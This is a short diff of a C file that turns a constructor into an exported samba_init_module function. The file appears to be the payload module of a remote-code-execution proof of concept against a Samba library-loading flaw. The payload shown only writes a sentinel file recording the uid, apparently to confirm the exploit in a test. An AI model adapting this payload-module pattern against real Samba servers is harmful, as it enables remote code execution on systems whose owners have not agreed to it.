@@ -15,8 +15,13 @@ static long raw_syscall(long n, long a, long b, long c, long d, long e, long f)
     return out;
 }
 
-__attribute__((constructor))
-static void p6_init(void)
+/* The vulnerable loader: dlopen() -> dlsym(samba_init_module) -> call.
+ * A -nostdlib constructor attribute never fires reliably (the entry needs
+ * .init_array machinery the build does not wire), and no symbol means the
+ * dlsym miss unloads before any side effect. The export IS the CVE
+ * payload-module contract. */
+__attribute__((visibility("default")))
+void samba_init_module(void)
 {
     const char path[] = "/scratch/rce-sentinel";
     char record[] = "P6-loaded-uid=\n";
